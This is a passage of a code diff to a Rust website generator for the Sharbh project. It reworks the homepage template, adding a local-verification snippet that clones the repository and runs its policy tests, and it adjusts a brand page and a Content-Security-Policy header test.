+<div><p class=\"ed-eyebrow\">VERIFY LOCALLY</p><h2>Reproduce policy checks on your machine</h2><p class=\"ed-lead\">Clone the repository and run the Cedar policy test suite with zero Node toolchain.</p><div class=\"ed-cta-row\"><a class=\"btn btn-primary\" href=\"{}\">Attack vs. Contain</a><a class=\"btn btn-secondary\" href=\"https://github.com/Tantrh/sharbh\" rel=\"noopener noreferrer\" target=\"_blank\">GitHub Source</a></div></div>\n\
+<pre class=\"ed-snippet\"><code>git clone https://github.com/Tantrh/sharbh.git &amp;&amp; cd sharbh\ncargo test -p srx-policy</code></pre>\n\
 </div>\n\
 </section>\n",
-        resolver.asset("brand/icon.jpg"),
         html_escape(&nar.positioning.headline),
         html_escape(&nar.positioning.subhead),
         html_escape(&primary_cta_href),
-        icon("terminal"),
         html_escape(&active_cta.primary_label),
-        html_escape(&secondary_cta_href),
-        icon("zap"),
-        html_escape(&active_cta.secondary_label),
-        render_hero_contain_panel(resolver, data.contain_catalog.scenarios.len()),
-        render_workspace_verify_panel(),
-        render_hero_diff_triage_panel(),
-        themed_svg_pair(
-            resolver,
-            "topology",
-            "Sharbh srxd kernel and six native surfaces topology",
-            880,
-            410
-        ),
-        themed_svg_pair(
-            resolver,
-            "budgets",
-            "Sharbh pre-binary target resource and prompt budgets",
-            880,
-            356
-        ),
+        html_escape(&secondary_cta_url),
+        html_escape(&resolver.href(&format!("{}/", p.specs))),
+        data.workspace_crate_count,
+        html_escape(&resolver.href("/tools/")),
+        data.facts.dossiers.total,
+        html_escape(&resolver.href(&format!("{}/", p.research))),
+        data.catalog.papers.len(),
+        html_escape(&resolver.href("/build-manifest.json")),
+        html_escape(&resolver.href("/contain/")),
+        render_ipc_topology_static_svg(),
+        html_escape(&resolver.href("/roadmap/")),
         data.workspace_crate_count,
         data.facts.dossiers.total,
         data.catalog.papers.len(),
-        resolver.href(&format!("{}/", p.specs)),
-        icon("arrow-right"),
-        data.facts.dossiers.total,
-        resolver.href("/tools/verdict/supersede/"),
-        data.facts.dossiers.supersede,
-        resolver.href("/tools/verdict/foundation/"),
-        data.facts.dossiers.foundation,
-        resolver.href("/tools/verdict/interop/"),
-        data.facts.dossiers.interop,
-        resolver.href("/tools/verdict/disqualified/"),
-        data.facts.dossiers.disqualified,
-        resolver.href("/docs/guides/gtm/"),
-        data.six_framework_tool_count,
-        data.tools.len(),
-        icon("arrow-right"),
-        resolver.href("/roadmap/"),
-        icon("arrow-right"),
-        data.workspace_crate_count,
-        data.facts.dossiers.total,
-        data.catalog.papers.len(),
-        icon("cpu"),
-        resolver.href("/surfaces/"),
-        icon("arrow-right"),
-        render_ipc_topology_svg(),
-        icon("sparkles"),
-        resolver.href("/contain/"),
-        icon("arrow-right"),
-        resolver.href("/learn/play/"),
-        icon("arrow-right"),
-        render_home_micro_playground(
-            &|r| resolver.href(r),
-            Some(tour_studio_href.as_str()),
-            tour_replay_href.as_deref(),
-        ),
-        render_parity_hub_buttons(resolver, &[]),
-        html_escape(&nar.trinity.section_heading),
-        html_escape(&nar.trinity.decoupling_note),
-        resolver.href("/brand/"),
-        icon("arrow-right"),
-        icon("arrow-right"),
-        html_escape(&nar.maturity.verify_command),
-        nx_sections = render_sharbh_nx_sections(SiteTarget::Website, resolver),
-        brand_href = html_escape(&resolver.href("/brand/")),
-        lockups_href = html_escape(&format!("{}#lockups", resolver.href("/brand/"))),
-        foundry_url = html_escape(&resolver.asset("brand/foundry-hero.jpg")),
-        trinity_lockup_pair = themed_svg_pair(
-            resolver,
-            "trinity-lockup",
-            "Tantrh horizontal convergence lockup uniting Shulni, Sharbh, and Prangri",
-            960,
-            220
-        ),
-        tools_href = html_escape(&resolver.href("/tools/")),
-        matrix_href = html_escape(&resolver.href("/matrix/")),
-        roadmap_href = html_escape(&resolver.href("/roadmap/")),
-        benchmarks_href = html_escape(&resolver.href("/benchmarks/")),
-        docs_href = html_escape(&resolver.href("/docs/")),
-        dossiers_total = data.facts.dossiers.total,
+        html_escape(&resolver.href("/contain/")),
     );
     let web_home_json_ld = render_home_json_ld(
         &data.facts.version,
@@ -6576,6 +5731,7 @@ fn render_brand_page(
         resolver.href(&format!("{}/voice-kit/", p.guides)),
         icon("arrow-right")
     );
+    s.push_str("<input class=\"theme-radio\" type=\"checkbox\" id=\"cvd-safe\">");
     for (idx, &(radio_id, _, _, _, _, _)) in THEME_FAMILIES.iter().enumerate() {
         let checked = if idx == 0 { " checked" } else { "" };
         s.push_str(&format!(
@@ -7044,7 +6200,6 @@ mod canonical_url_tests {
             assert!(headers.contains("/*\n  Content-Security-Policy: default-src 'none'; script-src 'none'; style-src 'self'; img-src 'self'; media-src 'none'; font-src 'self'; connect-src 'none'; frame-ancestors 'none'; form-action 'none'; base-uri 'none'; object-src 'none'\n  Cache-Control: no-cache, must-revalidate"));
             for stem in [
                 "/assets/site.*",
-                "/assets/themes.*",
                 "/assets/nx.*",
                 "/assets/arcade.*",
                 "/assets/flagship.*",
